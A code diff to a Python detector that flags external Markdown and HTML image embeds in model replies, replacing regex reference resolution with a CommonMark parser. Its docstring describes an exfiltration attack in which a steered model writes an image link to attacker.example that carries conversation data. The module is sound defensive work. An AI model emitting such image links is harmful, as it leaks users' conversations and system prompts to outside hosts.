@@ -3,9 +3,9 @@
 A chat UI that renders Markdown fetches every image in a model reply. When the
 model can be steered into writing ``![x](https://attacker.example/?d=...)``,
 the rendered message becomes a one-way channel for leaking the conversation,
-the system prompt or anything else in context. This module provides a small,
-dependency-free detector for external image embeds in model responses:
-Markdown inline images, Markdown reference images and HTML ``<img>`` tags.
+the system prompt or anything else in context. This module provides a small
+detector for external image embeds in model responses: Markdown inline images,
+Markdown reference images and HTML ``<img>`` tags.
 """
 
 import re
@@ -13,7 +13,12 @@ from dataclasses import dataclass
 from re import Pattern
 from urllib.parse import urlsplit
 
+from markdown_it import MarkdownIt
+
 LOOPBACK_HOSTS = ("localhost", "127.0.0.1", "::1")
+
+_COMMONMARK = MarkdownIt("commonmark")
+_HTTP_URL = re.compile(r"(?:https?:)?//", re.IGNORECASE)
 
 
 @dataclass(frozen=True)
@@ -34,7 +39,8 @@ class MarkdownExfilDetector:
         allowed_hosts: Hosts that do not count as external, for example a
             local UI serving its own images. Defaults to ``LOOPBACK_HOSTS``.
         detect_reference_images: Whether to resolve reference-style images
-            (``![alt][id]`` plus a ``[id]: https://...`` definition) too.
+            (``![alt][id]``, ``![alt][]`` or ``![alt]`` plus a
+            ``[id]: https://...`` definition) too.
     """
 
     DEFAULT_PATTERNS: tuple[MarkdownExfilPattern, ...] = (
@@ -53,12 +59,6 @@ class MarkdownExfilDetector:
                 re.IGNORECASE,
             ),
         ),
-    )
-
-    REFERENCE_USE = re.compile(r"!\[[^\]\n]*\]\[(?P<label>[^\]\n]+)\]")
-    REFERENCE_DEFINITION = re.compile(
-        r"^[ \t]{0,3}\[(?P<label>[^\]\n]+)\]:[ \t]*<?(?P<url>(?:https?:)?//[^)\s>]+)",
-        re.MULTILINE,
     )
 
     def __init__(
@@ -103,18 +103,22 @@ class MarkdownExfilDetector:
         return False
 
     def _has_external_reference_image(self, response: str) -> bool:
-        definitions: dict[str, str] = {}
-        for match in self.REFERENCE_DEFINITION.finditer(response):
-            definitions.setdefault(
-                match.group("label").strip().lower(), match.group("url")
-            )
+        if "![" not in response or "]:" not in response:
+            return False
+        # A definition can come before or after the image, and code or a
+        # paragraph can hide either, so a CommonMark parser resolves them.
+        env: dict = {}
+        tokens = _COMMONMARK.parse(response, env)
+        destinations = {
+            reference["href"]
+            for reference in env.get("references", {}).values()
+            if _HTTP_URL.match(reference["href"])
+            and self._is_external(reference["href"])
+        }
         return any(
-            self._is_external(definitions[label])
-            for label in (
-                match.group("label").strip().lower()
-                for match in self.REFERENCE_USE.finditer(response)
-            )
-            if label in definitions
+            child.type == "image" and child.attrGet("src") in destinations
+            for token in tokens
+            for child in token.children or ()
         )
 
     def _is_external(self, url: str) -> bool:
